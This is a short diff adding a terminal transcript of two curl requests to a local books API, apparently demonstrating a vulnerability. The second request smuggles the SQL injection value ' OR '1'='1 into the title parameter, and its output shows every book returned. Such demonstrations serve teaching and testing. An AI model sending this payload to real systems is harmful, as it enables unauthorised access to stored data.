@@ -1,0 +1,5 @@
+$ curl "http://localhost:8000/books?title=Dune"
+[{"title":"Dune","author":"Frank Herbert"}]
+
+$ curl "http://localhost:8000/books?title='%20OR%20'1'='1"
+[{"title":"Dune","author":"Frank Herbert"},{"title":"Emma","author":"Jane Austen"},{"title":"Ulysses","author":"James Joyce"}]
